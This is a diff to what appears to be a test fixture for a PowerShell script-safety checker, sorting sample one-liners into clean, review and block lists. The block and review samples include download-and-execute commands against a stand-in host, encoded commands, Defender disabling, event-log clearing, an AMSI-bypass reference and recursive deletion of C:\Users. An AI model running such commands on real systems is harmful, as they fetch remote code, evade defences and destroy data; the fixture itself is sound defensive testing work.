@@ -9,7 +9,8 @@ $clean = @(
     '1..3 | ForEach-Object -Begin { $s = 0 } -Process { $s += $_ } -End { $s }',
     '$l = New-Object -TypeName System.Collections.ArrayList',
     '[string[]]$names = @("a", "b"); $names[0].Replace("a", "c")',
-    '[pscustomobject]@{ Name = "ok"; Count = [int]"42" }'
+    '[pscustomobject]@{ Name = "ok"; Count = [int]"42" }',
+    '[CmdletBinding()] param([Parameter(Mandatory)][ValidateNotNullOrEmpty()][string]$Name = "ok"); Write-Output $Name'
 )
 $review = @(
     'Remove-Item C:\Users -Recurse -Force', 'if ($env:OS -eq "Windows_NT") { Set-Content C:\a.txt x }', 'gci C:\ | % Delete',
@@ -41,7 +42,9 @@ $review = @(
     'class X { [System.IO.StreamWriter]$w = "C:\evil.txt" }',
     '$env:PATH = "C:\evil"',
     '[string]$env:PSModulePath = "\\evil\share"',
-    '[System.IO.Path]::GetTempFileName()'
+    '[System.IO.Path]::GetTempFileName()',
+    '(Get-Variable ExecutionContext -ValueOnly).SessionState.LanguageMode = "FullLanguage"',
+    '[System.Runtime.InteropServices.DllImport("kernel32.dll")] param()'
 )
 $block = @(
     'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
@@ -64,7 +67,10 @@ $block = @(
     "wevtutil 'cl' Security",
     'Add-Type -MemberDefinition "[DllImport(\"ntdll.dll\")] public static extern int NtAllocateVirtualMemory();"',
     'class Evil { static [void] Go() { Set-MpPreference -DisableRealtimeMonitoring $true } }',
-    'class Evil { static [void] Go() { powershell -enc SQBFAFgA } }'
+    'class Evil { static [void] Go() { powershell -enc SQBFAFgA } }',
+    '[PowerShell]::Create().AddScript((iwr http://example.invalid/a.ps1)).Invoke()',
+    '$ExecutionContext.InvokeCommand.NewScriptBlock((iwr http://example.invalid/a.ps1)).Invoke()',
+    '[Ref].Assembly.GetType("System.Management.Automation.Amsi`Utils")'
 )
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
 $failed = 0
